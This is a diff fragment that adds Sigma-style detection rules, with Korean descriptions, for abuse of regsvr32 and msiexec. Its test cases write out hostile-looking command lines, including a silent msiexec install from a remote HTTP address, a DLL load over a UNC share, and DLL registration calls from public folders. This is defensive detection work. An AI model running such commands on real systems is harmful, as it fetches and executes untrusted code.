+        - OriginalFileName: REGSVR32.EXE
+      sel_unc:
+        CommandLine|re: '(?i)\s"?\\\\[^\\]+\\'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe /s \\203.0.113.4\share\a.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe /s C:\Windows\System32\vbscript.dll'}}
+
+  # ------------------------------------------------------------------ msiexec
+  - key: lbe-msiexec-remote-package
+    title: msiexec 로 인터넷 주소의 설치 파일 바로 설치
+    description: Windows Installer(msiexec)에 웹 주소를 넣어 MSI 를 받자마자 설치한다. 악성코드가 설치 형태로 위장해 들어오는 수법이다.
+    level: high
+    tags: [attack.t1218.007]
+    falsepositives: [사내 배포 서버에서 MSI 를 직접 설치하는 관리 스크립트]
+    detection:
+      sel_img:
+        - Image|endswith: '\msiexec.exe'
+        - OriginalFileName: msiexec.exe
+      sel_url:
+        CommandLine|contains: ['http://', 'https://']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec /q /i http://198.51.100.8/upd.msi'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec.exe /i https://files.example.com/x.png /qn'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec.exe /i "C:\Install\agent.msi" /qn'}}
+
+  - key: lbe-msiexec-dll-register
+    title: msiexec /y·/z 로 DLL 등록 함수 실행
+    description: msiexec 의 /y(또는 /z) 옵션으로 DLL 의 등록 함수를 호출해 임의 코드를 실행한다. 설치와 무관하게 DLL 을 실행하는 우회 수법이다.
+    level: high
+    tags: [attack.t1218.007]
+    detection:
+      sel_img:
+        - Image|endswith: '\msiexec.exe'
+        - OriginalFileName: msiexec.exe
+      sel_opt:
+        CommandLine|re: '(?i)\s[/-][yz]\s*"?[a-z]:\\'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec.exe /y C:\Users\Public\a.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec.exe /x {11111111-2222-3333-4444-555555555555} /qn'}}
+
+  - key: lbe-msiexec-public-path
+    title: msiexec 가 공용·로그 폴더 등 이상한 위치의 MSI 설치
+    description: msiexec 로 C:\Users\Public·PerfLogs·휴지통 같은 위치의 설치 파일을 실행한다. 정상 설치 파일은 이런 곳에 잘 두지 않는다.
+    level: medium
+    tags: [attack.t1218.007]
+    detection:
+      sel_img:
+        - Image|endswith: '\msiexec.exe'
+        - OriginalFileName: msiexec.exe
+      sel_path:
+        CommandLine|contains: ['\Users\Public\', '\PerfLogs\', '\$Recycle.Bin\', '%PUBLIC%', '\Windows\Tasks\', '\Windows\Fonts\']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec /i C:\Users\Public\x.msi /quiet'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', CommandLine: 'msiexec /i "C:\Users\kim\Downloads\7z2301-x64.msi"'}}
+
+  - key: lbe-msiexec-from-script-host
+    title: 스크립트(VBS/JS/HTA)가 msiexec 실행
+    description: wscript·cscript·mshta 스크립트가 msiexec 를 실행했다. 악성 스크립트가 원격 설치 파일로 악성코드를 설치하는 모습이다.
+    level: high
+    tags: [attack.t1218.007]
+    detection:
+      sel_img:
+        - Image|endswith: '\msiexec.exe'
+        - OriginalFileName: msiexec.exe
+      sel_parent:
+        ParentImage|endswith: ['\wscript.exe', '\cscript.exe', '\mshta.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'msiexec /q /i C:\Users\kim\AppData\Local\Temp\a.msi'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: 'msiexec /i "C:\Users\kim\Downloads\app.msi"'}}
